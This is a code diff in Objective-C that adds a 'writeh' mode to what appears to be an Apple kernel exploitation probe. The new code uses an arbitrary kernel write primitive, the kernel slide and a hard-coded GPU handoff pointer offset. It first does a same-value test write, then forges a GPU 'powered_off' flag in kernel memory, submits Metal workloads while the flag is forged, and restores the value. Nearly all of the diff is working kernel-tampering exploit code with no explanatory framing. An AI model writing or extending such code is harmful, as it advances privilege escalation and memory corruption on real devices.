@@ -752,6 +752,64 @@ static void ProbeRunIdle(uint64_t slide, void (^add)(NSString*)) {
     }
 }
 
+static void ProbeRunWriteH(uint64_t slide, void (^add)(NSString*)) {
+    uint64_t handoffVA = 0;
+    if (!ProbeReadU64(kProbeIOUATHandoffPtr + slide, &handoffVA) || !handoffVA) {
+        add(@"writeh: handoff pointer unavailable");
+        return;
+    }
+    add([NSString stringWithFormat:@"writeh: handoff @%#llx", (unsigned long long)handoffVA]);
+    uint64_t w648 = 0, w638 = 0, w630 = 0;
+    ProbeReadU64(handoffVA + 0x648, &w648);
+    ProbeReadU64(handoffVA + 0x638, &w638);
+    ProbeReadU64(handoffVA + 0x630, &w630);
+    add([NSString stringWithFormat:@"writeh: before H+0x630=%#llx H+0x638=%#llx H+0x648=%#llx",
+         (unsigned long long)w630, (unsigned long long)w638, (unsigned long long)w648]);
+    /* Step 1: same-value 64-bit write to an unused word to test writability without changing state. */
+    int s1 = krw_kwrite64(handoffVA + 0x648, w648);
+    uint64_t r648 = 0;
+    ProbeReadU64(handoffVA + 0x648, &r648);
+    add([NSString stringWithFormat:@"writeh: same-value write H+0x648 status=%d err=%@ readback=%#llx",
+         s1, krw_last_error(), (unsigned long long)r648]);
+    if (s1 != KRWStatusOK) {
+        add(@"writeh: handoff page same-value write failed; stopping");
+        return;
+    }
+    /* Step 2: forge powered_off (H+0x638 bit0 = 1), run a short GPU map/submit workload, then restore. */
+    uint64_t forged = (w638 & ~0xffULL) | 1ULL;
+    int s2 = krw_kwrite64(handoffVA + 0x638, forged);
+    uint64_t r638 = 0;
+    ProbeReadU64(handoffVA + 0x638, &r638);
+    add([NSString stringWithFormat:@"writeh: powered_off write status=%d err=%@ readback=%#llx",
+         s2, krw_last_error(), (unsigned long long)r638]);
+    if (s2 == KRWStatusOK && (r638 & 0xff) == 1) {
+        ProbeChurnState st;
+        if (ProbeChurnStart(&st, add)) {
+            NSArray<id<MTLCommandQueue>>* queues = (__bridge NSArray<id<MTLCommandQueue>>*)st.queuesPtr;
+            NSArray<id<MTLBuffer>>* pool = (__bridge NSArray<id<MTLBuffer>>*)st.poolPtr;
+            id<MTLComputePipelineState> pso = (__bridge id<MTLComputePipelineState>)st.psoPtr;
+            if (queues.count && pool.count && pso) {
+                for (int round = 1; round <= 4; ++round) {
+                    long s = ProbeMetalSubmitOnce(queues[0], pool[round % pool.count], pso);
+                    add([NSString stringWithFormat:@"writeh: forged-poweroff submit %d status=%ld", round, s]);
+                    usleep(150 * 1000);
+                }
+            }
+            usleep(400 * 1000);
+            uint64_t after638 = 0;
+            ProbeReadU64(handoffVA + 0x638, &after638);
+            add([NSString stringWithFormat:@"writeh: after workload H+0x638=%#llx", (unsigned long long)after638]);
+            ProbeChurnStop(&st);
+            usleep(300 * 1000);
+        }
+    }
+    int s3 = krw_kwrite64(handoffVA + 0x638, w638);
+    uint64_t r638b = 0;
+    ProbeReadU64(handoffVA + 0x638, &r638b);
+    add([NSString stringWithFormat:@"writeh: restore powered_off status=%d readback=%#llx",
+         s3, (unsigned long long)r638b]);
+}
+
 void ProbeRun(NSString* mode, void (^completion)(BOOL, NSString*)) {
     void (^finish)(BOOL, NSString*) = [completion copy];
     NSString* probeMode = [mode copy] ?: @"full";
@@ -763,6 +821,7 @@ void ProbeRun(NSString* mode, void (^completion)(BOOL, NSString*)) {
     BOOL doDeath = [probeMode isEqualToString:@"death"];
     BOOL doReset = [probeMode isEqualToString:@"reset"];
     BOOL doIdle = [probeMode isEqualToString:@"idle"];
+    BOOL doWriteH = [probeMode isEqualToString:@"writeh"];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
       ProbeReportReset();
       NSMutableArray<NSString*>* lines = [NSMutableArray array];
@@ -844,6 +903,9 @@ void ProbeRun(NSString* mode, void (^completion)(BOOL, NSString*)) {
       }
       if (doIdle) {
         ProbeRunIdle(info.kernelSlide, add);
+      }
+      if (doWriteH) {
+        ProbeRunWriteH(info.kernelSlide, add);
       }
 
       add([@"counters@pre-deinit " stringByAppendingString:ProbeCountersSummary()]);
